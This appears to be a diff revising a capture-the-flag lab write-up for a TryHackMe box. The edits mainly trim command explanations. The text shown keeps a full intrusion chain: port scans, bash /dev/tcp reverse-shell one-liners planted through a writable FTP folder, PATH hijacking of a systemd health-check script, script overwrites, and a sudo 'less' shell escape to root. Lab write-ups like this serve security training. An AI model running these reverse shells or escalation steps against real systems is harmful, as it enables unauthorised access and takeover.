@@ -26,14 +26,6 @@ PORT   STATE SERVICE
 Nmap done: 1 IP address (1 host up) scanned in 21.60 seconds
 ```
 
-**Breakdown:**
-
-- `sudo` runs the scan with root privileges
-- `nmap` the port scanner
-- `-p-` scans all 65535 TCP ports
-- `10.112.170.69` the target IP
-- `-T4` the "aggressive" timing template
-
 Only two ports open. Followed up with a version/script scan against both:
 
 ```shell
@@ -72,12 +64,6 @@ Service detection performed. Please report any incorrect results at https://nmap
 Nmap done: 1 IP address (1 host up) scanned in 3.07 seconds
 ```
 
-**Breakdown:**
-
-- `sudo nmap -p21,22 10.112.170.69` scans just the two open ports
-- `-sV` service/version detection
-- `-sC` default safe script set
-
 The NSE scripts already flagged the key facts: `vsftpd 3.0.5` allows anonymous login, and `incoming/` is world-writable.
 
 ## Foothold via FTP — recon_user
@@ -95,7 +81,7 @@ Files are processed automatically on arrival.
 Invalid formats are ignored.
 ```
 
-So anything dropped in `incoming/` gets picked up and run automatically — a straightforward way onto the box. Built a reverse shell payload and set up a listener:
+So anything dropped in `incoming/` gets picked up and run automatically—a straightforward way onto the box. Built a reverse shell payload and set up a listener:
 
 ```shell
 ┌──(—REDACTED—㉿kali)-[~]
@@ -106,11 +92,6 @@ So anything dropped in `incoming/` gets picked up and run automatically — a st
 
 listening on [any] 4444 ...
 ```
-
-**Breakdown:**
-
-- `echo '...' > revshell.sh` writes a one-liner reverse shell into a local file: `bash -c "..."` runs the quoted command in a new bash process; `bash -i` starts an interactive bash; `>& /dev/tcp/—REDACTED—/4444` redirects both stdout and stderr into a TCP connection to the attacker's listener, which bash's built-in `/dev/tcp` pseudo-device opens; `0>&1` redirects stdin from the same connection, completing the two-way pipe
-- `nc -lvnp 4444` starts a netcat listener: `-l` listen mode, `-v` verbose, `-n` skip DNS resolution, `-p 4444` the local port to listen on
 
 Reconnected to the FTP session, navigated into `incoming/`, and uploaded the payload there, since that's the directory the README said gets processed automatically:
 
@@ -153,15 +134,6 @@ recon_user@tryhackme-2404:~$ export TERM=xterm-256color
 recon_user@tryhackme-2404:~$ stty rows 52 cols 236
 ```
 
-**Breakdown:**
-
-- `python3 -c 'import pty; pty.spawn("/bin/bash")'` run inside the raw shell, spawns a proper pseudo-terminal bash, which enables job control, tab completion and command history
-- `^Z` suspends the netcat listener process on the local (attacker) side, backgrounding it
-- `stty raw -echo` puts the local terminal into raw mode and disables local echo, so keystrokes pass straight through to the remote shell instead of being processed or echoed twice
-- `fg` resumes the backgrounded netcat process in the foreground, now that the local terminal is set up to work with it properly
-- `export TERM=xterm-256color` sets the remote shell's `TERM` variable so terminal-aware programs behave correctly
-- `stty rows 52 cols 236` tells the remote shell the local terminal's actual dimensions, so things like text wrapping and `clear` work as expected
-
 This upgrade sequence is reused identically at each later stage of this lab, so it's only shown in full here.
 
 ### Question — What is the flag found in the recon_user's home directory?
@@ -184,7 +156,7 @@ recon_user@tryhackme-2404:~$ id
 uid=1001(recon_user) gid=1001(recon_user) groups=1001(recon_user),1002(dev_user),1005(devops)
 ```
 
-`recon_user` turned out to be a member of the `dev_user` group — worth checking what that unlocks. Searched for files owned by `dev_user`:
+`recon_user` turned out to be a member of the `dev_user` group. Searched for files owned by `dev_user`:
 
 ```shell
 recon_user@tryhackme-2404:~$ find / -user 'dev_user' -type f 2>/dev/null 
@@ -199,11 +171,7 @@ recon_user@tryhackme-2404:~$ find / -user 'dev_user' -type f 2>/dev/null
 /home/dev_user/.bash_logout
 ```
 
-**Breakdown:**
-
-- `find / -user 'dev_user' -type f 2>/dev/null` searches the whole filesystem for regular files owned by `dev_user`, discarding permission-denied noise
-
-Cut the search short with Ctrl+C once `/opt/dev/backup.sh` turned up, since that's exactly the kind of script-run-by-another-user setup this pipeline is built around. Checked its permissions:
+Cut the search short with Ctrl+C once `/opt/dev/backup.sh` turned up. Checked its permissions:
 
 ```shell
 recon_user@tryhackme-2404:~$ cd /opt/dev
@@ -273,7 +241,7 @@ dev_user@tryhackme-2404:/opt/dev/bin$ cat ps
 setsid bash -i >& /dev/tcp/10.82.84.138/5557 0>&1
 ```
 
-A fake `ps` script was already sitting here, pointed at some unrelated IP — not useful directly, but a strong hint that something on this box calls `ps` without a full path and can be hijacked via `PATH`. Searched for files owned by `monitor_user` to find what that might be:
+A fake `ps` script was already sitting here, pointed at some unrelated IP—not useful directly, but a strong hint that something on this box calls `ps` without a full path and can be hijacked via `PATH`. Searched for files owned by `monitor_user` to find what that might be:
 
 ```shell
 dev_user@tryhackme-2404:/opt/dev/bin$ find / -type f -user 'monitor_user' -ls 2>/dev/null | grep -v proc
@@ -283,11 +251,6 @@ dev_user@tryhackme-2404:/opt/dev/bin$ find / -type f -user 'monitor_user' -ls 2>
       365      4 -rwxr-xr-x   1 monitor_user monitor_user       98 Apr 29  2026 /usr/local/bin/healthcheck
      1204     64 -rw-r--r--   1 monitor_user monitor_user    58124 Feb  2  2026 /var/log/monitor.log
 ```
-
-**Breakdown:**
-
-- `find / -type f -user 'monitor_user' -ls 2>/dev/null` same style of ownership search as before, with `-ls` for a detailed listing
-- `| grep -v proc` filters out the noisy `/proc` entries that show up for the running `find` process itself
 
 The cgroup path confirms there's a systemd service called `healthcheck.service` running as `monitor_user`. `/var/log/monitor.log` turned out to just be a huge dump of periodic `ps` output, so not worth reproducing here. The script itself was the interesting part:
 
@@ -311,7 +274,42 @@ dev_user@tryhackme-2404:/opt/dev/bin$ echo $PATH
 /tmp:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/usr/games:/usr/local/games:/snap/bin
 ```
 
-Okay, I'm blind. `/tmp` isn't writable. Went with `/opt/dev/bin` instead, which `dev_user` already owns outright:
+`/tmp` didn't work, so I switched to `/opt/dev/bin`, which `dev_user` owns. The reason is that `export PATH` only changes my own shell. `healthcheck.service` runs as `monitor_user` with its own `PATH`, set in the unit file:
+
+```shell
+dev_user@tryhackme-2404:/opt/dev/bin$ systemctl list-units --type=service | grep healthch
+
+  healthcheck.service                            loaded active running System Health Check
+
+dev_user@tryhackme-2404:/opt/dev/bin$ systemctl status healthcheck.service
+
+● healthcheck.service - System Health Check
+     Loaded: loaded (/etc/systemd/system/healthcheck.service; static)
+     Active: active (running) since Mon 2026-07-27 12:14:41 UTC; 39min ago
+TriggeredBy: ● healthcheck.timer
+   Main PID: 602 (healthcheck)
+      Tasks: 2 (limit: 1094)
+     Memory: 1.7M (peak: 3.4M)
+        CPU: 11.520s
+     CGroup: /system.slice/healthcheck.service
+             ├─ 602 /bin/bash /usr/local/bin/healthcheck
+             └─3270 sleep 5
+
+dev_user@tryhackme-2404:/opt/dev/bin$ cat /etc/systemd/system/healthcheck.service
+
+[Unit]
+Description=System Health Check
+
+[Service]
+Type=simple
+User=monitor_user
+Environment=PATH=/opt/dev/bin:/usr/local/bin:/usr/bin
+ExecStart=/usr/local/bin/healthcheck
+```
+
+(This specific terminal output is from [this writeup](https://medium.com/@fuad.khan713/tryhackme-ctf-writeup-jump-9be1d9a2acf1); I had neglected to copy mine during my engagement)
+
+The unit file confirms it: `User=monitor_user` and a `PATH` that puts `/opt/dev/bin` ahead of `/usr/local/bin`.
 
 ```shell
 dev_user@tryhackme-2404:/opt/dev/bin$ export PATH=/opt/dev/bin:$PATH
@@ -322,13 +320,7 @@ dev_user@tryhackme-2404:/opt/dev/bin$ echo 'bash -c "bash -i >& /dev/tcp/—REDA
 dev_user@tryhackme-2404:/opt/dev/bin$ chmod 777 ps
 ```
 
-**Breakdown:**
-
-- `export PATH=/opt/dev/bin:$PATH` prepends `/opt/dev/bin` to `PATH`, ahead of the system directories where the real `ps` lives
-- `echo '...' > /opt/dev/bin/ps` overwrites the existing decoy script with a reverse shell payload, reusing the same `/dev/tcp` one-liner as before
-- `chmod 777 ps` makes it executable by anyone, since `healthcheck.service` runs as `monitor_user`, not `dev_user`
-
-Set up a listener and triggered the script:
+Set up a listener. I also ran the script manually, although the service would have picked up the file by itself:
 
 ```shell
 ┌──(—REDACTED—㉿kali)-[~]
@@ -352,7 +344,7 @@ bash: no job control in this shell
 monitor_user@tryhackme-2404:/$ 
 ```
 
-The connection came back as `monitor_user`, matching the `healthcheck.service` account — confirming the script's `ps aux` call picked up the planted binary. Stabilised the shell the same way as before.
+The connection came back as `monitor_user`. Stabilised the shell the same way as before.
 
 ### Question — What is the flag found in the monitor_user's home directory?
 
@@ -400,7 +392,7 @@ drwxrwxr-x 2 monitor_user monitor_user 4096 Feb  2  2026 data
 -rwxr-xr-x 1 monitor_user monitor_user   90 Feb  2  2026 deploy_helper.sh
 ```
 
-`deploy_helper.sh` is owned outright by `monitor_user` — the current user — so it can be overwritten directly, no group tricks or `PATH` games needed this time:
+`deploy_helper.sh` is owned by `monitor_user`—the current user—so it can be overwritten directly this time:
 
 ```shell
 monitor_user@tryhackme-2404:/opt/app$ echo 'bash -c "bash -i >& /dev/tcp/—REDACTED—/4448 0>&1"' > deploy_helper.sh
@@ -430,7 +422,7 @@ connect to [—REDACTED—] from (UNKNOWN) [10.112.170.69] 42640
 ops_user@tryhackme-2404:/opt/app$ 
 ```
 
-This landed straight in a usable shell without the usual `bash: cannot set terminal process group` warning, so no stabilisation was needed this time.
+This landed straight in a usable shell without the usual `bash: cannot set terminal process group` warning.
 
 ### Question — What is the flag found in the ops_user's home directory?
 
@@ -454,7 +446,7 @@ User ops_user may run the following commands on tryhackme-2404:
     (root) NOPASSWD: /usr/bin/less
 ```
 
-`ops_user` can run `less` as root with no password — a well-known GTFOBins escalation, since `less` can drop into a shell from within its pager interface:
+`ops_user` can run `less` as root with no password. Consulted GTFOBins for the one-liner. 
 
 ![GTFOBins page for less showing the sudo shell escape via less /etc/hosts then !/bin/sh.](./img/jump-gtfobins-less-sudo.png)
 
@@ -466,7 +458,7 @@ ops_user@tryhackme-2404:/opt/app$ sudo less /etc/hosts
 
 - `sudo less /etc/hosts` opens the file in `less`, running as root per the `sudoers` entry
 
-Inside the `less` pager, typed `!/bin/sh` — `less` passes anything after `!` to the shell, and since `less` itself is running as root, that shell inherits root's privileges:
+Inside the `less` pager, typed `!/bin/sh`—`less` passes anything after `!` to the shell, and since `less` itself is running as root, that shell inherits root's privileges:
 
 ```shell
 root@tryhackme-2404:/opt/app# 
